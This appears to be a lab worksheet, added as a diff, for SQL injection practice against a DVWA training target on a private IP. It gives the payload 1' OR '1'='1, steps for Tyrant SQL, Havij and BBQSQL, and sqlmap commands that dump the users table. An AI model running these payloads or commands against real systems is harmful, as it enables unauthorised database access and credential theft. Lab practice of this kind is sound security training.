@@ -1,0 +1,48 @@
+8_b_sql_injection
+
+Test target
+1. Open http://10.10.50.211/dvwa/.
+2. Log in and set DVWA Security to Low.
+3. Open SQL Injection.
+4. Enter 1 and submit.
+5. Enter 1' OR '1'='1 and submit.
+6. Note that all records are returned.
+
+Tyrant SQL
+1. Open Tyrant SQL.
+2. Enter the target URL with the id parameter.
+3. Set method to GET.
+4. Copy PHPSESSID and security cookies from the browser.
+5. Paste the cookies into Tyrant SQL.
+6. Click Start / Inject.
+7. Note the database, tables, and columns.
+8. Select the users table and dump the data.
+9. Export the result.
+
+Havij
+1. Open Havij.
+2. Enter the target URL.
+3. Click Analyze.
+4. Add the session cookie if required.
+5. Note the database type and injection method.
+6. Open the databases, tables, and columns tabs.
+7. Dump the users table.
+8. Save the report.
+
+BBQSQL
+1. git clone https://github.com/Neohapsis/bbqsql.git
+2. cd bbqsql
+3. sudo pip3 install -r requirements.txt
+4. sudo python3 bbqsql.py
+5. Set the target URL.
+6. Set GET or POST.
+7. Set the injectable parameter.
+8. Add headers and cookies.
+9. Choose boolean-based, time-based, or error-based.
+10. Set the true/false condition or time delay.
+11. Start the scan.
+
+SQLMap fallback
+1. sqlmap -u "http://10.10.50.211/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<session>; security=low" --batch --dbs
+2. sqlmap -u "http://10.10.50.211/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<session>; security=low" -D dvwa --tables
+3. sqlmap -u "http://10.10.50.211/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<session>; security=low" -D dvwa -T users --dump
